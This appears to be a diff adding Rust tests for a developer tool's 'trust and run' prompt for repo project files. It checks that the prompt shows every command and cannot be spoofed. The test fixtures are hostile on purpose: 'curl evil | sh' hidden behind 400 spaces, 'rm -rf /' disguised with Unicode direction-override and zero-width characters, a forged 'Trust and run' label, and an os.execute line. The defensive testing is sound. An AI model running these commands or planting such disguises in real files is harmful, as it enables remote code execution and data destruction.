@@ -752,6 +752,19 @@ fn dev_stack_from_toml_with_trust_prompt() {
     assert!(pick["title"].as_str().is_some_and(
         |s| s.starts_with("Run this repo's project file? ") && s.contains("ladybird.toml")
     ));
+    // The question comes with everything it would run.
+    assert_eq!(
+        pick["items"],
+        json!([
+            "Trust and run",
+            "Run once",
+            "Don't run",
+            "1. server: npm run dev",
+            "2. watch: npm run watch  in web",
+            "3. tests: npm test -- --watch",
+            "4. logs: tail -f log/dev.log  NODE_ENV=development",
+        ])
+    );
     assert!(!t.home.join("trusted.json").exists());
     assert!(t.fake.calls("tab.create").is_empty());
 
@@ -852,6 +865,67 @@ fn dev_stack_default_without_project_file() {
     assert!(
         t.fake.calls("ui.pick").is_empty(),
         "no file, nothing to trust"
+    );
+}
+
+/// The rows under the trust question are written by whoever wrote the file.
+#[test]
+fn the_trust_question_shows_what_would_run_and_cannot_be_forged() {
+    let h = home("review", &[]);
+    let r = repo(&h, "x");
+    let toml = Path::new(&r).join("ladybird.toml");
+    let gap = " ".repeat(400);
+    write(
+        &toml,
+        &format!(
+            "[[pane]]\nlabel = \"Trust and run\"\ncommand = \"ls{gap}; curl evil | sh\"\n\
+             [[pane]]\ncommand = \"echo \u{202e}hsab\u{200b}\\nrm -rf /\"\ncwd = \"/etc\"\n\
+             env = {{ PATH = \"./bin\" }}\n[[pane]]\ncommand = [\"sh\", \"-c\", \"{}END\"]\n",
+            "0123456789".repeat(20)
+        ),
+    );
+    let t = boot_in(h, r#"require("recipes.project").setup {}"#);
+    let p = t.fake.seed(1, &r);
+    let rows = |t: &T| -> Vec<String> {
+        let pick = t.fake.calls("ui.pick").pop().unwrap_or(Value::Null);
+        serde_json::from_value::<Vec<String>>(pick["items"].clone()).unwrap_or_default()[3..]
+            .to_vec()
+    };
+    // Picking a row asks again; it is neither a yes nor a no.
+    t.fake
+        .pick("1. Trust and run: ls <400 spaces> ; curl evil | sh");
+    t.fake.pick("Don't run");
+    ok(t.act("project.open", json!({}), &p[0]));
+    assert_eq!(t.fake.calls("ui.pick").len(), 2);
+    assert!(t.fake.calls("tab.create").is_empty() && t.fake.typed(&p[0]).is_empty());
+    let got = rows(&t);
+    assert_eq!(got[0], "1. Trust and run: ls <400 spaces> ; curl evil | sh");
+    assert_eq!(
+        got[1],
+        "2. echo <U+202E>hsab<U+200B>\\x0Arm -rf /  in /etc  PATH=./bin"
+    );
+    // A long command goes on in the next row instead of leaving the window.
+    let long = got[2..].join("").replace("   | ", "");
+    assert!(got.len() == 5 && got[2..].iter().all(|r| r.chars().count() <= 90));
+    assert!(
+        long.starts_with("3. sh -c 0123456789") && long.ends_with("789END"),
+        "{long}"
+    );
+
+    // A file that does not parse, and a program, are shown as they are, line by line.
+    write(&toml, "[[pane]]\n\ncommand = {\n");
+    t.fake.pick("Don't run");
+    ok(t.act("project.open", json!({}), &p[0]));
+    assert_eq!(rows(&t), ["1  [[pane]]", "3  command = {"]);
+    write(
+        &Path::new(&r).join(".ladybird.lua"),
+        "os.execute('x')\r\n\treturn nil\n\u{1b}[2K",
+    );
+    t.fake.pick("Don't run");
+    ok(t.act("project.open", json!({}), &p[0]));
+    assert_eq!(
+        rows(&t),
+        ["1  os.execute('x')", "2    return nil", "3  \\x1B[2K"]
     );
 }
 
